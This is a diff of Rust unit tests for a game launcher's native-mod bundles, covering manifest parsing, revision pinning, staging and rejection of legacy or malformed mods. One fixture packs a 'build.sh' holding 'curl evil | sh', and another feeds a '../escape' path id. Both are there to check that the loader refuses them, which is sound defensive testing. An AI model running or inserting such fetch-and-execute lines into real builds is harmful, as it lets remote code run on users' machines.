-    fn a_cancelling_head_on_a_hook_point_warns() {
-        let mods = [bundle_of(
-            "alpha",
-            "[[injection]]\nid = \"stop\"\nhook = \"frame\"\nkind = \"HEAD\"\ncancellable = true\n",
-        )];
-        assert_eq!(
-            warn_conflicts(&mods),
-            ["alpha's `stop` can cancel at hook `frame` HEAD: a Break skips the later injections and the function's body."]
-        );
-    }
-
-    /// Cancellation is allowed on the interior kinds too, but what a Break
-    /// skips there is less than the body: only `HEAD` is said.
-    #[test]
-    fn a_cancelling_interior_kind_stays_quiet() {
-        let mods = [bundle_of(
-            "alpha",
-            "[[injection]]\nid = \"stop\"\nhook = \"tick\"\nkind = \"BEFORE_CALL\"\n\
-             cancellable = true\n",
-        )];
-        assert!(warn_conflicts(&mods).is_empty());
-    }
-
-    #[test]
-    fn a_cancelling_injection_on_a_raw_target_stays_quiet() {
-        // Whether a raw target fires a hook point only the catalog knows,
-        // which the launcher does not read.
-        let mods = [bundle_of(
-            "alpha",
-            "[[injection]]\nid = \"stop\"\ntarget = \"game::tick\"\nkind = \"HEAD\"\n\
-             cancellable = true\n",
-        )];
-        assert!(warn_conflicts(&mods).is_empty());
-    }
-
-    #[test]
-    fn one_mod_with_two_injections_on_one_site_stays_quiet() {
-        let mods = [bundle_of(
-            "alpha",
-            "[[injection]]\nid = \"first\"\nhook = \"frame\"\nkind = \"HEAD\"\n\
-             [[injection]]\nid = \"second\"\nhook = \"frame\"\nkind = \"HEAD\"\n",
-        )];
-        assert!(warn_conflicts(&mods).is_empty());
-    }
-
-    #[test]
-    fn a_manifest_without_injections_builds_an_empty_list() {
-        let mods = [bundle_of("alpha", "")];
-        assert!(mods[0].injections.is_empty());
-        assert!(warn_conflicts(&mods).is_empty());
-    }
-
-    #[test]
-    fn an_entry_without_a_site_is_left_out() {
-        let mods = [bundle_of(
-            "alpha",
-            "[[injection]]\nid = \"broken\"\nkind = \"HEAD\"\n",
-        )];
-        assert!(mods[0].injections.is_empty());
+    fn retired_native_fields_are_refused_before_bundle_projection() {
+        let root = dir("retired-native-fields");
+        write_bundle(&root, "alpha", "");
+        for field in ["injection", "internals"] {
+            fs::write(
+                root.join(NATIVE_MANIFEST),
+                project_manifest("alpha", "1", A, B) + &format!("[[native.{field}]]\n"),
+            )
+            .unwrap();
+            let error = bundles(&root).unwrap_err();
+            assert!(error.contains("unknown field"), "{error}");
+            assert!(error.contains(field), "{error}");
+        }
+        fs::remove_dir_all(root).unwrap();
     }
 
     #[test]
@@ -2647,103 +4340,245 @@ mod tests {
         write_bundle(&one, "hello", "fn hook() {}");
         let found = bundles(&one).unwrap();
         assert_eq!(
-            (found[0].id.as_str(), found[0].version.as_str()),
+            (
+                found[0].manifest.id.as_str(),
+                found[0].manifest.version.as_str()
+            ),
             ("hello", "0.1.0")
         );
         let many = dir("many");
         write_bundle(&many.join("b"), "beta", "fn hook() {}");
         write_bundle(&many.join("a"), "alpha", "fn hook() {}");
         fs::create_dir_all(many.join("notes")).unwrap();
-        let ids: Vec<String> = bundles(&many).unwrap().into_iter().map(|b| b.id).collect();
+        let ids: Vec<String> = bundles(&many)
+            .unwrap()
+            .into_iter()
+            .map(|b| b.manifest.id)
+            .collect();
         assert_eq!(ids, ["alpha", "beta"]);
         assert!(bundles(&many.join("notes")).is_err());
-    }
-
-    #[test]
-    fn mixin_input_excludes_trait_only_bundles_but_keeps_trait_injections() {
-        let root = dir("mixed-mixin-input");
-        let incoming = root.join("incoming");
-        for (id, injection) in [
-            ("plain", ""),
-            ("ordinary", "[[injection]]\nid = 'ordinary'\n"),
-            ("trait_injection", "[[injection]]\nid = 'hook'\ntarget = 'horizon_client::game::tick'\nkind = 'HEAD'\ntrait_method = 'tick'\n"),
-        ] {
-            let bundle = incoming.join(id);
-            fs::create_dir_all(bundle.join("engine")).unwrap();
-            fs::write(bundle.join("engine/Cargo.toml"), "[package]\nname = 'example'\nversion = '1.0.0'\n").unwrap();
-            fs::write(bundle.join(MANIFEST), format!("[mod]\nid = '{id}'\nversion = '1'\n[api]\npath = 'engine'\n{injection}")).unwrap();
-        }
-        let mods = bundles(&incoming).unwrap();
-        assert!(!mods[1].mixins_content);
-        assert!(mods[0].mixins_content && mods[2].mixins_content);
-        let key = inject_cache::key("rev", "mixins", Profile::Performance, &mods).unwrap();
-        let without_plain: Vec<_> = mods.iter().filter(|b| b.id != "plain").cloned().collect();
-        assert_ne!(
-            key,
-            inject_cache::key("rev", "mixins", Profile::Performance, &without_plain).unwrap()
-        );
-
-        let injections = inject::prepare(&mods, &root).unwrap();
-        assert_eq!(injections.len(), 1);
-        let input = root.join("mixins");
-        stage_mixins(&mods, &input).unwrap();
-        assert!(!input.join("plain").exists());
-        assert!(input.join("ordinary").join(MANIFEST).is_file());
-        assert!(input
-            .join("trait_injection")
-            .join("horizon-trait-injection-0.rs")
-            .is_file());
-        let manifest = fs::read_to_string(input.join("trait_injection").join(MANIFEST)).unwrap();
-        assert!(manifest.contains("horizon-trait-injection-0.rs"));
-        assert!(!manifest.contains("trait_method"));
-
-        for id in ["plain", "ordinary"] {
-            fs::create_dir_all(incoming.join(id).join("data")).unwrap();
-            fs::write(incoming.join(id).join("data/table.txt"), id).unwrap();
-        }
-        let stage = root.join("stage");
-        stage_trait_data(&mods, &stage).unwrap();
-        let read =
-            |id: &str| fs::read_to_string(stage.join("native-data").join(id).join("table.txt"));
-        assert_eq!(read("plain").unwrap(), "plain");
-        assert!(read("ordinary").is_err(), "horizon-mixins stages it");
-        fs::remove_dir_all(root).unwrap();
     }
 
     const A: &str = "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa";
     const B: &str = "bbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbb";
 
-    /// An unpacked `.hnmod`, as the registry ships one (horizon_mods::index::native).
     fn write_native(at: &Path, id: &str, horizon: &str, mixins: &str) {
-        let manifest = serde_json::json!({"schema": 1, "id": id, "version": "0.3.0", "game": "26.3",
-            "horizon": horizon, "mixins": mixins});
-        fs::create_dir_all(at.join("mixins").join(id)).unwrap();
-        fs::write(at.join(NATIVE_MANIFEST), manifest.to_string()).unwrap();
-        let toml = format!(
-            "[mod]\nid = \"{id}\"\nversion = \"0.3.0\"\n[compatibility]\nhorizon_revision = \"{horizon}\"\n"
+        write_bundle(at, id, "pub fn marker() {}\n");
+        fs::write(
+            at.join(NATIVE_MANIFEST),
+            project_manifest(id, "0.3.0", horizon, mixins),
+        )
+        .unwrap();
+    }
+
+    #[test]
+    fn native_mods_for_another_game_revision_are_rejected() {
+        let root = dir("revision-mismatch");
+        write_native(&root.join("matching"), "matching", A, B);
+        write_native(&root.join("other"), "other", B, B);
+        let mods = bundles(&root).unwrap();
+        assert_eq!(
+            mismatch(&mods, A).as_deref(),
+            Some("other → bbbbbbb; the build uses aaaaaaa")
         );
-        fs::write(at.join("mixins").join(id).join(MANIFEST), toml).unwrap();
+        assert!(mismatch(&mods[..1], A).is_none());
+        fs::remove_dir_all(root).unwrap();
     }
 
     #[test]
     fn a_registry_download_is_a_bundle_with_its_pins() {
-        let d = dir("hnmod");
+        let d = dir("hmod");
         write_native(&d.join("veinminer"), "veinminer", A, B);
         write_bundle(&d.join("local"), "hello", "fn hook() {}");
         let found = bundles(&d).unwrap();
         assert_eq!(found.len(), 2);
-        assert_eq!(found[1].id, "veinminer");
-        assert_eq!(found[1].dir, d.join("veinminer/mixins/veinminer"));
-        assert_eq!(found[1].horizon.as_deref(), Some(A));
-        assert_eq!(found[1].mixins.as_deref(), Some(B));
-        assert_eq!(
-            (found[0].horizon.as_ref(), found[0].mixins.as_ref()),
-            (None, None)
+        assert_eq!(found[1].manifest.id, "veinminer");
+        assert_eq!(found[1].dir, d.join("veinminer"));
+        assert_eq!(found[1].native().horizon, A);
+        assert_eq!(found[1].native().mixins, B);
+        assert_eq!(found[0].native().horizon, A);
+    }
+
+    #[test]
+    fn flat_projects_use_manifest_identity_and_reject_old_roots() {
+        let root = dir("project-layout");
+        write_native(&root, "example", A, B);
+        assert_eq!(bundle_in(&root).unwrap().unwrap().manifest.id, "example");
+        // Cargo's different name/version do not change mod identity.
+        assert_eq!(bundle_in(&root).unwrap().unwrap().manifest.version, "0.3.0");
+        fs::write(
+            root.join(NATIVE_MANIFEST),
+            project_manifest("../escape", "1", A, B),
+        )
+        .unwrap();
+        assert!(bundle_in(&root).is_err());
+        fs::write(
+            root.join(NATIVE_MANIFEST),
+            project_manifest("example", "1", A, B),
+        )
+        .unwrap();
+        for old in [
+            "horizon-native.json",
+            "horizon-mixin.toml",
+            "native",
+            "rust",
+        ] {
+            fs::write(root.join(old), "").unwrap();
+            assert!(bundle_in(&root).is_err(), "{old}");
+            fs::remove_file(root.join(old)).unwrap();
+        }
+        fs::remove_dir_all(root).unwrap();
+    }
+
+    /// A native `.hmod` in the format from before the SDK, as the player's FPS Counter was.
+    fn write_legacy_hmod(path: &Path) -> Vec<u8> {
+        let mut zip = zip::ZipWriter::new(std::io::Cursor::new(Vec::new()));
+        let options = zip::write::SimpleFileOptions::default();
+        for (name, body) in [
+            ("horizon-native.json", "{\"id\": \"fps_counter\"}"),
+            (
+                "rust/src/lib.rs",
+                "pub fn hook() {}
+",
+            ),
+        ] {
+            zip.start_file(name, options).unwrap();
+            zip.write_all(body.as_bytes()).unwrap();
+        }
+        let bytes = zip.finish().unwrap().into_inner();
+        fs::write(path, &bytes).unwrap();
+        bytes
+    }
+
+    /// `id`'s project from `d` as a flat `.hmod` in `home`'s native folder, its manifest followed by
+    /// `extra`.
+    fn install_hmod(d: &Path, home: &Path, id: &str, extra: &str) {
+        let mut zip = zip::ZipWriter::new(
+            fs::File::create(home.join(INSTALLED).join(format!("{id}.hmod"))).unwrap(),
         );
+        for file in [NATIVE_MANIFEST, "Cargo.toml", "src/lib.rs"] {
+            zip.start_file(file, zip::write::SimpleFileOptions::default())
+                .unwrap();
+            zip.write_all(&fs::read(d.join(file)).unwrap()).unwrap();
+            if file == NATIVE_MANIFEST {
+                zip.write_all(extra.as_bytes()).unwrap();
+            }
+        }
+        zip.finish().unwrap();
+    }
+
+    #[test]
+    fn a_mod_with_the_removed_inject_stops_the_build_only_when_on() {
+        let _guard = scratch_state();
+        let (veinminer, listener) = (dir("inject-src-a"), dir("inject-src-b"));
+        write_native(&veinminer, "veinminer", A, B);
+        write_native(&listener, "listener", A, B);
+        let home = dir("inject-home");
+        fs::create_dir_all(home.join(INSTALLED)).unwrap();
+        install_hmod(&veinminer, &home, "veinminer", "");
+        install_hmod(
+            &listener,
+            &home,
+            "listener",
+            "[[inject]]\nid='tick'\nat='game::tick'\nkind='head'\nwith='tick'\n",
+        );
+        crate::browser::java::set_enabled(&home, "veinminer", true).unwrap();
+        crate::browser::java::set_enabled(&home, "listener", false).unwrap();
+        let ids: Vec<_> = bundles(&installed_mods(&home).unwrap())
+            .unwrap()
+            .into_iter()
+            .map(|b| b.manifest.id)
+            .collect();
+        assert_eq!(ids, ["veinminer"]);
+        let on = |home: &Path| -> Vec<String> {
+            crate::native_status::enabled(home)
+                .into_iter()
+                .map(|m| m.0)
+                .collect()
+        };
+        assert_eq!(on(&home), ["veinminer"]);
+
+        crate::browser::java::set_enabled(&home, "listener", true).unwrap();
+        let error = installed_mods(&home).unwrap_err();
+        assert!(
+            error.starts_with("listener (") && error.contains("[[inject]]"),
+            "{error}"
+        );
+        assert_eq!(on(&home), ["listener", "veinminer"]);
+        for d in [veinminer, listener, home] {
+            let _ = fs::remove_dir_all(d);
+        }
+    }
+
+    #[test]
+    fn an_old_format_native_mod_is_left_out_and_the_others_build() {
+        let _guard = scratch_state();
+        let d = dir("legacy-src");
+        write_native(&d, "veinminer", A, B);
+        let home = dir("legacy-home");
+        fs::create_dir_all(home.join(INSTALLED)).unwrap();
+        let legacy = home.join(INSTALLED).join("fps_counter.hmod");
+        let bytes = write_legacy_hmod(&legacy);
+        let mut zip = zip::ZipWriter::new(
+            fs::File::create(home.join(INSTALLED).join("veinminer.hmod")).unwrap(),
+        );
+        for file in [NATIVE_MANIFEST, "Cargo.toml", "src/lib.rs"] {
+            zip.start_file(file, zip::write::SimpleFileOptions::default())
+                .unwrap();
+            zip.write_all(&fs::read(d.join(file)).unwrap()).unwrap();
+        }
+        zip.finish().unwrap();
+        crate::browser::java::set_enabled(&home, "veinminer", true).unwrap();
+
+        let out = installed_mods(&home).unwrap();
+        let ids: Vec<_> = bundles(&out)
+            .unwrap()
+            .into_iter()
+            .map(|b| b.manifest.id)
+            .collect();
+        assert_eq!(ids, ["veinminer"]);
+        let enabled: Vec<_> = crate::native_status::enabled(&home)
+            .into_iter()
+            .map(|m| m.0)
+            .collect();
+        assert_eq!(enabled, ["veinminer"], "the old file asks for no build");
+        clear_log().unwrap();
+        warn_legacy(&home);
+        let log = fs::read_to_string(log_path()).unwrap();
+        assert!(
+            log.starts_with("warning: ") && log.contains("fps_counter.hmod"),
+            "{log}"
+        );
+        assert_eq!(fs::read(&legacy).unwrap(), bytes, "left as it was");
+        let _ = fs::remove_dir_all(d);
+        let _ = fs::remove_dir_all(home);
+    }
+
+    #[test]
+    fn only_old_format_native_mods_means_no_native_mods() {
+        let _guard = scratch_state();
+        let home = dir("legacy-only-home");
+        fs::create_dir_all(home.join(INSTALLED)).unwrap();
+        let legacy = home.join(INSTALLED).join("fullbright.hmod");
+        let bytes = write_legacy_hmod(&legacy);
+
+        let enabled = crate::native_status::enabled(&home);
+        assert!(enabled.is_empty(), "{enabled:?}");
+        assert_eq!(
+            crate::native_status::state(&enabled, None),
+            crate::native_status::State::NoMods,
+            "Play needs no native build"
+        );
+        let error = installed_mods(&home).unwrap_err();
+        assert!(error.contains("No native mod is turned on"), "{error}");
+        assert_eq!(fs::read(&legacy).unwrap(), bytes, "left as it was");
+        let _ = fs::remove_dir_all(home);
     }
 
     #[test]
     fn installed_mods_are_the_checked_files_of_those_turned_on() {
+        // `installed_mods` empties the one staging folder: the other tests using it wait.
+        let _guard = scratch_state();
         let d = dir("installed-src");
         write_native(&d, "veinminer", A, B);
         let home = dir("installed-home");
@@ -2752,7 +4587,7 @@ mod tests {
             let mut zip =
                 zip::ZipWriter::new(fs::File::create(home.join(INSTALLED).join(name)).unwrap());
             let options = zip::write::SimpleFileOptions::default();
-            for file in [NATIVE_MANIFEST, "mixins/veinminer/horizon-mixin.toml"] {
+            for file in [NATIVE_MANIFEST, "Cargo.toml", "src/lib.rs"] {
                 zip.start_file(file, options).unwrap();
                 zip.write_all(&fs::read(d.join(file)).unwrap()).unwrap();
             }
@@ -2762,14 +4597,42 @@ mod tests {
             }
             zip.finish().unwrap();
         };
-        pack("veinminer.hnmod", None);
+        pack("veinminer.hmod", None);
         assert!(installed_mods(&home).is_err(), "off until turned on");
         crate::browser::java::set_enabled(&home, "veinminer", true).unwrap();
         let out = installed_mods(&home).unwrap();
         let found = bundles(&out).unwrap();
         assert_eq!(
-            (found[0].id.as_str(), found[0].horizon.as_deref()),
-            ("veinminer", Some(A))
+            fs::read(found[0].dir.join("src/lib.rs")).unwrap(),
+            b"pub fn marker() {}\n"
+        );
+        let injected = d.join("injected-project");
+        write_native(&injected, "injected", A, B);
+        fs::write(
+            injected.join(NATIVE_MANIFEST),
+            project_manifest("injected", "0.3.0", A, B)
+                + "[[native.module]]\nid='marker'\nfile='crates/horizon-client/src/game.rs'\nname='marker'\nsource='src/lib.rs'\n",
+        )
+        .unwrap();
+        let mut mods = found.clone();
+        mods.push(bundle_in(&injected).unwrap().unwrap());
+        let staged = d.join("tool-input");
+        let tool_mods = stage_mixins(&mods, &staged).unwrap();
+        assert_eq!(tool_mods.len(), 1);
+        assert_eq!(tool_mods[0].manifest.id, "injected");
+        assert!(!staged.join("veinminer").exists());
+        assert!(staged.join("injected/horizon-mixin.toml").is_file());
+        assert_eq!(
+            fs::read(staged.join("injected/src/lib.rs")).unwrap(),
+            b"pub fn marker() {}\n"
+        );
+        assert!(!staged.join("injected/native").exists());
+        assert_eq!(
+            (
+                found[0].manifest.id.as_str(),
+                found[0].native().horizon.as_str()
+            ),
+            ("veinminer", A)
         );
         // What a build records of it is what the Mods page compares: up to date, not Needs rebuild.
         assert_eq!(
@@ -2780,24 +4643,16 @@ mod tests {
                 source_digest(&found[0])
             )]
         );
-        repin(&found[0], "f".repeat(40).as_str()).unwrap();
-        assert_ne!(
-            crate::native_status::enabled(&home)[0].2,
-            source_digest(&found[0]),
-            "a build reads the digest before repinning its copy"
-        );
-        pack(
-            "veinminer.hnmod",
-            Some(("mixins/veinminer/data/table.bin", "data")),
-        );
+        pack("veinminer.hmod", Some(("data/veinminer/table.bin", "data")));
         let out = installed_mods(&home).unwrap();
-        let path = out.join("veinminer/mixins/veinminer/data/table.bin");
+        let path = out.join("veinminer/data/veinminer/table.bin");
         assert_eq!(fs::read(&path).unwrap(), b"data");
         let first = version_for(
             A,
             B,
-            Profile::Performance,
+            Profile::Optimized,
             Target::Client,
+            None,
             &bundles(&out).unwrap(),
         )
         .unwrap();
@@ -2807,392 +4662,111 @@ mod tests {
             version_for(
                 A,
                 B,
-                Profile::Performance,
+                Profile::Optimized,
                 Target::Client,
+                None,
                 &bundles(&out).unwrap()
             )
             .unwrap()
         );
-        pack("veinminer.hnmod", Some(("build.sh", "curl evil | sh")));
+        pack("veinminer.hmod", Some(("build.sh", "curl evil | sh")));
         assert!(installed_mods(&home).is_err(), "only Rust and TOML sources");
     }
 
+    /// A source (and its commit date) is used only when the releases list pins it.
     #[test]
-    fn the_mods_of_one_build_pin_one_revision() {
-        let pinned = |id: &str, horizon: Option<&str>| Bundle {
-            id: id.into(),
-            version: "1".into(),
-            dir: PathBuf::new(),
-            horizon: horizon.map(str::to_owned),
-            mixins: None,
-            hooks: None,
-            injections: Vec::new(),
-            api: None,
-            mixins_content: false,
-        };
-        let never = || -> Result<String, String> { panic!("a pin wins") };
-        fn get(b: &Bundle) -> Option<&String> {
-            b.horizon.as_ref()
-        }
-        let same = [
-            pinned("a", Some(A)),
-            pinned("b", None),
-            pinned("c", Some(A)),
-        ];
-        assert_eq!(agreed(&same, "Horizon", get, never).unwrap(), A);
-        let none = [pinned("a", None)];
-        assert_eq!(agreed(&none, "Horizon", get, || Ok(B.into())).unwrap(), B);
-        let split = [pinned("veinminer", Some(A)), pinned("minimap", Some(B))];
-        let err = agreed(&split, "Horizon", get, never).unwrap_err();
-        assert!(
-            err.contains("veinminer → aaaaaaa") && err.contains("minimap → bbbbbbb"),
-            "{err}"
+    fn a_source_no_list_pins_is_refused() {
+        let keys = crate::dist::tests::Keys::new();
+        let snapshot = keys.snapshot_of(serde_json::json!({
+            "tags": [], "bases": ["https://dl.example/{tag}/{file}"],
+            "objects": {format!("horizon-mixins@{A}"):
+                {"sha256": "1".repeat(64), "size": 5, "date": "2026-12-01T00:00:00Z"}}
+        }));
+        let pinned = pinned_object(&snapshot, &format!("horizon-mixins@{A}")).unwrap();
+        assert_eq!(
+            (pinned.size, pinned.date.as_str()),
+            (5, "2026-12-01T00:00:00Z")
         );
-        let bad = [pinned("a", Some("nightly"))];
-        assert!(agreed(&bad, "Horizon", get, never).is_err());
+        assert!(pinned_object(&snapshot, &format!("horizon-mixins@{B}")).is_err());
+        assert!(pinned_object(&snapshot, &format!("horizon@{A}")).is_err());
     }
 
+    /// One operation reads one snapshot from start to end, an operation inside it the same one;
+    /// outside an operation the records are read each time.
     #[test]
-    fn mods_made_for_different_revisions_build_on_the_newest() {
-        let pinned = |id: &str, horizon: Option<&str>, mixins: Option<&str>| Bundle {
-            id: id.into(),
-            version: "1".into(),
-            dir: PathBuf::new(),
-            horizon: horizon.map(str::to_owned),
-            mixins: mixins.map(str::to_owned),
-            hooks: None,
-            injections: Vec::new(),
-            api: None,
-            mixins_content: false,
-        };
-        let c = "c".repeat(40);
-        // a is the oldest commit, then b, then c.
-        let date = |r: &str| -> Result<String, String> {
-            Ok(match &r[..1] {
-                "a" => "2026-10-28T00:00:00Z",
-                "b" => "2026-10-29T00:00:00Z",
-                _ => "2026-10-30T00:00:00Z",
+    fn one_native_operation_reads_one_snapshot() {
+        let keys = crate::dist::tests::Keys::new();
+        {
+            let _build = Operation::with(Ok(keys.snapshot(serde_json::json!([]))));
+            let taken = lists();
+            assert!(std::rc::Rc::ptr_eq(&taken, &lists()));
+            {
+                let _inner = Operation::with(Err("another read".into()));
+                assert!(std::rc::Rc::ptr_eq(&taken, &lists()));
             }
-            .into())
-        };
-        let never = || -> Result<String, String> { panic!("a pin wins") };
-        fn horizon(b: &Bundle) -> Option<&String> {
-            b.horizon.as_ref()
+            assert!(std::rc::Rc::ptr_eq(&taken, &lists()));
+            // Under an outer operation (a build holding its lease), a start fetches nothing.
+            let _under_lease = Operation::starting(|| panic!("refreshed under the lease"));
+            assert!(listed(|s| Ok(s.roles.epoch)).is_ok());
         }
-        fn mixins(b: &Bundle) -> Option<&String> {
-            b.mixins.as_ref()
-        }
-        let split = [
-            pinned("veinminer", Some(B), Some(&c)),
-            pinned("lookat", Some(A), Some(A)),
-            pinned("zoom", None, None),
-        ];
-        assert_eq!(
-            newest(&split, "Horizon", horizon, never, None, date).unwrap(),
-            B
-        );
-        // horizon-mixins: never older than a pin, and the launcher's own when it is newer.
-        assert_eq!(
-            newest(&split, "horizon-mixins", mixins, never, Some(B), date).unwrap(),
-            c
-        );
-        let older = [pinned("a", None, Some(A)), pinned("b", None, Some(B))];
-        assert_eq!(
-            newest(&older, "horizon-mixins", mixins, never, Some(&c), date).unwrap(),
-            c
-        );
-        // One pin, or the same one everywhere: that pin, and no date is asked for.
-        let no_date = |_: &str| -> Result<String, String> { panic!("no date needed") };
-        let same = [pinned("a", Some(A), None), pinned("b", Some(A), None)];
-        assert_eq!(
-            newest(&same, "Horizon", horizon, never, None, no_date).unwrap(),
-            A
-        );
-        let offline = |_: &str| -> Result<String, String> { Err("offline".into()) };
-        let err = newest(&split, "Horizon", horizon, never, None, offline).unwrap_err();
-        assert!(err.contains("offline"), "{err}");
-        // What the player is shown: each mod made for another revision, and the build's.
-        assert_eq!(
-            mismatch(&split, B).unwrap(),
-            "lookat → aaaaaaa; the build uses bbbbbbb"
-        );
-        assert_eq!(mismatch(&same, A), None);
-        let hooked = [Bundle {
-            hooks: Some(1),
-            ..pinned("minimap", Some(A), None)
-        }];
-        assert_eq!(mismatch(&hooked, B), None, "hook mods follow the build");
+        assert!(!std::rc::Rc::ptr_eq(&lists(), &lists()));
     }
 
     #[test]
-    fn a_commit_date_is_asked_once_and_kept() {
-        let d = dir("commit-dates");
-        let file = d.join(DATES);
-        let ask = |_: &str, r: &str| -> Result<String, String> { Ok(format!("date of {r}")) };
-        assert_eq!(
-            remembered(&file, "acme/x", A, ask).unwrap(),
-            format!("date of {A}")
-        );
-        let offline = |_: &str, _: &str| -> Result<String, String> { Err("offline".into()) };
-        assert_eq!(
-            remembered(&file, "acme/x", A, offline).unwrap(),
-            format!("date of {A}")
-        );
-        // Another repo or revision isn't known yet.
-        assert!(remembered(&file, "acme/y", A, offline).is_err());
-        assert!(remembered(&file, "acme/x", B, offline).is_err());
-        // A broken file is asked again and rewritten.
-        fs::write(&file, "not json").unwrap();
-        assert_eq!(
-            remembered(&file, "acme/x", B, ask).unwrap(),
-            format!("date of {B}")
-        );
-        assert_eq!(
-            remembered(&file, "acme/x", B, offline).unwrap(),
-            format!("date of {B}")
-        );
-    }
-
-    #[test]
-    fn mods_on_the_hook_points_follow_the_game_or_the_pins() {
-        assert_eq!(
-            hooks_in("x\npub(crate) const NATIVE_HOOKS_API: u32 = 3;\n"),
-            Some(3)
-        );
-        assert_eq!(hooks_in("const NATIVE_HOOKS_API: u32 = 3;"), None);
-        let mod_ = |id: &str, horizon: &str, hooks: Option<u32>| Bundle {
-            id: id.into(),
-            version: "1".into(),
-            dir: PathBuf::new(),
-            horizon: Some(horizon.into()),
-            mixins: None,
-            hooks,
-            injections: Vec::new(),
-            api: None,
-            mixins_content: false,
-        };
-        let c = "c".repeat(40);
-        // A (the game) has hook points v1, B v2, C none.
-        let at = |r: &str| match r.as_bytes()[0] {
-            b'a' => Some(1),
-            b'b' => Some(2),
-            _ => None,
-        };
-        let none = || None;
-        let zoom = [mod_("zoom", B, Some(1)), mod_("minimap", &c, Some(1))];
-        assert_eq!(
-            with_hooks(&zoom, A.into(), true, none, at).unwrap(),
-            A,
-            "the game's own"
-        );
-        let tested = [mod_("zoom", A, Some(1))];
-        assert_eq!(
-            with_hooks(&tested, c.clone(), true, none, at).unwrap(),
-            A,
-            "an older game"
-        );
-        assert_eq!(
-            with_hooks(&tested, B.into(), false, none, at).unwrap(),
-            B,
-            "v1 mods on v2"
-        );
-        let newer = [mod_("recipes", B, Some(2))];
-        let err = with_hooks(&newer, A.into(), false, none, at).unwrap_err();
-        assert!(
-            err.contains("aaaaaaa") && err.contains("recipes (hook points v2)"),
-            "{err}"
-        );
-        assert_eq!(
-            with_hooks(&newer, A.into(), true, none, at).unwrap(),
-            B,
-            "its tested commit"
-        );
-        let pinned_only = [mod_("veinminer", B, None)];
-        assert_eq!(
-            with_hooks(&pinned_only, B.into(), false, none, at).unwrap(),
-            B
-        );
-    }
-
-    /// Players on launcher 0.2.31 (#5352): a rebuild that stayed on an older Horizon (A, hook
-    /// points v1), or a mod pinning it, met mods needing newer hook points, tested on different
-    /// commits, and the build was refused although the installed game (B) has them all.
-    #[test]
-    fn mods_needing_newer_hook_points_move_the_build_to_the_installed_game() {
-        let mod_ = |id: &str, horizon: &str, hooks: Option<u32>| Bundle {
-            id: id.into(),
-            version: "1".into(),
-            dir: PathBuf::new(),
-            horizon: Some(horizon.into()),
-            mixins: None,
-            hooks,
-            injections: Vec::new(),
-            api: None,
-            mixins_content: false,
-        };
-        let (c, d) = ("c".repeat(40), "d".repeat(40));
-        // A (the old build's revision) has hook points v1, B (the installed game) v7.
-        let at = |r: &str| match r.as_bytes()[0] {
-            b'a' => Some(1),
-            b'b' => Some(7),
-            _ => None,
-        };
-        let game = || Some(B.to_owned());
-        let hooked = [
-            mod_("zoom", &c, Some(1)),
-            mod_("recipes", &d, Some(2)),
-            mod_("xtoxray", B, Some(7)),
-        ];
-        assert_eq!(
-            with_hooks(&hooked, A.into(), true, game, at).unwrap(),
-            B,
-            "a rebuild that stayed on an older Horizon moves to the game"
-        );
-        let with_pin = [mod_("carryblock", A, None), mod_("recipes", &d, Some(2))];
-        let revision = with_hooks(&with_pin, A.into(), false, game, at).unwrap();
-        assert_eq!(revision, B, "a pinned mod no longer blocks the build");
-        let asked = mismatch(&with_pin, &revision).expect("the pinned mod waits for Build anyway");
-        assert!(
-            asked.contains("carryblock") && !asked.contains("recipes"),
-            "{asked}"
-        );
-        // A game without them still refuses, naming only the mods that don't fit.
-        let err = with_hooks(&hooked, A.into(), true, || Some(c.clone()), at).unwrap_err();
-        assert!(err.contains("recipes (hook points v2)"), "{err}");
-        assert!(err.contains("xtoxray (hook points v7)"), "{err}");
-        assert!(!err.contains("zoom"), "zoom builds on A: {err}");
-    }
-
-    #[test]
-    fn a_hooks_bundle_is_read_and_repinned_to_the_build() {
-        let d = dir("hooks");
+    fn unknown_manifest_fields_are_refused_by_the_typed_reader() {
+        let d = dir("unknown-field");
         write_native(&d, "zoom", A, B);
-        let json = fs::read_to_string(d.join(NATIVE_MANIFEST)).unwrap();
-        let json = json.replacen('}', ",\"hooks\":1}", 1);
-        fs::write(d.join(NATIVE_MANIFEST), json).unwrap();
-        let found = bundles(&d).unwrap();
-        assert_eq!(
-            (found[0].hooks, found[0].horizon.as_deref()),
-            (Some(1), Some(A))
-        );
-        repin(&found[0], B).unwrap();
-        let again = bundle(&found[0].dir, None).unwrap();
-        assert_eq!(
-            (again.id.as_str(), again.horizon.as_deref()),
-            ("zoom", Some(B))
-        );
+        let text = fs::read_to_string(d.join(NATIVE_MANIFEST)).unwrap();
+        for (name, value) in [("hooks", "1"), ("banana", "\"x\"")] {
+            fs::write(
+                d.join(NATIVE_MANIFEST),
+                format!("{text}\n{name} = {value}\n"),
+            )
+            .unwrap();
+            let error = bundles(&d).unwrap_err();
+            assert!(error.contains("unknown field"), "{error}");
+            assert!(error.contains(name), "{error}");
+        }
     }
 
-    #[test]
-    fn the_version_changes_with_the_revision_and_any_file_of_the_mods() {
-        let d = dir("key");
-        write_bundle(&d, "hello", "fn hook() {}");
-        let key = |revision: &str| {
-            version_for(
-                revision,
-                MIXINS_REV,
-                Profile::Performance,
-                Target::Client,
-                &bundles(&d).unwrap(),
-            )
-            .unwrap()
-        };
-        let first = key(A);
-        assert!(
-            first.starts_with("native-aaaaaaa-") && first.len() == "native-aaaaaaa-".len() + 12
-        );
-        assert!(is_native(&first) && !backend::is_game_tag(&first));
-        assert_eq!(first, key(A));
-        assert_ne!(first, key(B));
-        assert_ne!(
-            first,
-            version_for(
-                A,
-                B,
-                Profile::Performance,
-                Target::Client,
-                &bundles(&d).unwrap()
-            )
-            .unwrap()
-        );
-        fs::write(d.join("hook.rs"), "fn hook() { let _ = 1; }").unwrap();
-        assert_ne!(first, key(A));
-    }
-
-    #[test]
-    fn api_target_is_neither_copied_nor_hashed() {
-        let d = dir("api-target");
-        fs::create_dir_all(d.join("engine/target/debug")).unwrap();
-        fs::create_dir_all(d.join("other/target")).unwrap();
-        fs::create_dir_all(d.join("engine/empty")).unwrap();
-        fs::write(
-            d.join(MANIFEST),
-            "[mod]\nid = 'example'\nversion = '1'\n[api]\npath = 'engine'\n",
-        )
-        .unwrap();
-        fs::write(
-            d.join("engine/Cargo.toml"),
-            "[package]\nname = 'example'\nversion = '0.1.0'\n",
-        )
-        .unwrap();
-        fs::write(d.join("engine/target/debug/output"), "one").unwrap();
-        fs::write(d.join("other/target/keep"), "keep").unwrap();
